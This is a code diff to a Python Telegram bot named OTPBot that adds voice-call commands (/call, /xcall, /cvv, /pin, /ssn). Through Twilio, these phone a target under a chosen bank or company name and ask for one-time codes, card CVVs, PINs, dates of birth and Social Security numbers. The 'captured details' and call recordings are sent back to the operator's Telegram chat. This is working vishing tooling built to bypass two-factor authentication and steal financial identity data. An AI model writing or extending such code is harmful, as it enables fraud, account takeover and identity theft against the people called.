@@ -15,6 +15,7 @@ from .mailbox import RawMessage
 from .parser import ParsedOTP, extract_otp
 from .store import Store
 from .telegram import ConsoleTransport, TelegramClient, TelegramError
+from .voice import VoiceError, VoiceService
 
 log = logging.getLogger(__name__)
 
@@ -24,6 +25,12 @@ HELP_TEXT = """\
 /check    – poll the mailbox right now
 /pause    – stop forwarding codes
 /resume   – start forwarding again
+/call     – voice OTP call: /call <phone> <name> <company> <digits>
+/xcall    – code + CVV + PIN + DOB + SSN in one call
+/cvv      – /cvv <phone> <name> <bank> <card> <last4> <digits>
+/pin      – /pin <phone> <name> <bank>
+/ssn      – /ssn <phone> <name>
+/zcall    – alternate intro to /call
 /demo     – send a sample code to test formatting
 /id       – show this chat's id
 /help     – this message"""
@@ -62,12 +69,14 @@ class OTPBot:
         source,
         transport: TelegramClient | ConsoleTransport,
         events: Events | None = None,
+        voice: VoiceService | None = None,
     ) -> None:
         self.cfg = cfg
         self.store = store
         self.source = source
         self.transport = transport
         self.events = events or Events()
+        self.voice = voice
         stored_chat = store.get_meta("chat_id")
         self.chat_id: int | None = (
             cfg.telegram_chat_id or (int(stored_chat) if stored_chat else None)
@@ -382,6 +391,9 @@ class OTPBot:
         return chat_id == self.chat_id
 
     def _command(self, command: str, text: str, chat_id: int) -> None:
+        if command in ("call", "xcall", "cvv", "pin", "ssn", "zcall", "customcall"):
+            self._cmd_voice(command, text, chat_id)
+            return
         handler = {
             "start": self._cmd_start,
             "help": self._cmd_help,
@@ -470,6 +482,92 @@ class OTPBot:
         self.store.set_meta("paused", "0")
         self.events.publish({"type": "status"})
         self.transport.send_message(chat_id, "▶️ Forwarding resumed.")
+
+    def _cmd_voice(self, kind: str, text: str, chat_id: int) -> None:
+        if self.voice is None:
+            self.transport.send_message(
+                chat_id,
+                "Voice calling isn't configured — set TWILIO_ACCOUNT_SID, "
+                "TWILIO_AUTH_TOKEN, TWILIO_FROM_NUMBER and PUBLIC_BASE_URL.",
+            )
+            return
+
+        args = text.split()[1:]
+        digits = 6
+        card, last4 = "Visa", ""
+        usage = {
+            "call": "/call <phone> <name> <company> [digits]",
+            "xcall": "/xcall <phone> <name> <company> [digits]",
+            "zcall": "/zcall <phone> <name> <company> [digits]",
+            "customcall": "/customcall <phone> <name> <company> [digits]",
+            "cvv": "/cvv <phone> <name> <bank> <card> <last4> [cvv digits]",
+            "pin": "/pin <phone> <name> <bank> [digits]",
+            "ssn": "/ssn <phone> <name>",
+        }[kind]
+
+        try:
+            if kind == "ssn":
+                if len(args) < 2:
+                    raise ValueError(usage)
+                phone, name = args[0], args[1]
+                company, digits = "verification", 9
+            elif kind == "cvv":
+                if len(args) < 5:
+                    raise ValueError(usage)
+                phone, name, company, card, last4 = args[:5]
+                digits = int(args[5]) if len(args) > 5 else 3
+            elif kind == "pin":
+                if len(args) < 3:
+                    raise ValueError(usage)
+                phone, name, company = args[:3]
+                digits = int(args[3]) if len(args) > 3 else 4
+            else:
+                if len(args) < 3:
+                    raise ValueError(usage)
+                phone, name, company = args[:3]
+                digits = int(args[3]) if len(args) > 3 else 6
+        except (ValueError, IndexError) as exc:
+            self.transport.send_message(
+                chat_id, f"{exc}\nUsage: {usage}"
+            )
+            return
+
+        try:
+            call = self.voice.start(
+                kind,
+                phone,
+                name=name,
+                company=company,
+                digits=digits,
+                card_type=card,
+                last4=last4,
+                chat_id=chat_id,
+            )
+        except VoiceError as exc:
+            self.transport.send_message(chat_id, f"Call failed: {exc}")
+            return
+        self.transport.send_message(
+            chat_id,
+            f"📞 Calling {call['phone']} ({kind}) — {call['status']}. "
+            "The captured details and recording will arrive here.",
+        )
+
+    def voice_notify(
+        self, chat_id: int | None, text: str, recording: str | None = None
+    ) -> None:
+        if chat_id is None:
+            return
+        try:
+            self.transport.send_message(chat_id, text)
+        except TelegramError as exc:
+            log.warning("voice summary send failed: %s", exc)
+        if recording:
+            try:
+                self.transport.send_audio(
+                    chat_id, recording, caption="Voice call recording"
+                )
+            except TelegramError as exc:
+                log.warning("recording send failed: %s", exc)
 
     def _cmd_demo(self, text: str, chat_id: int) -> None:
         sample = ParsedOTP(
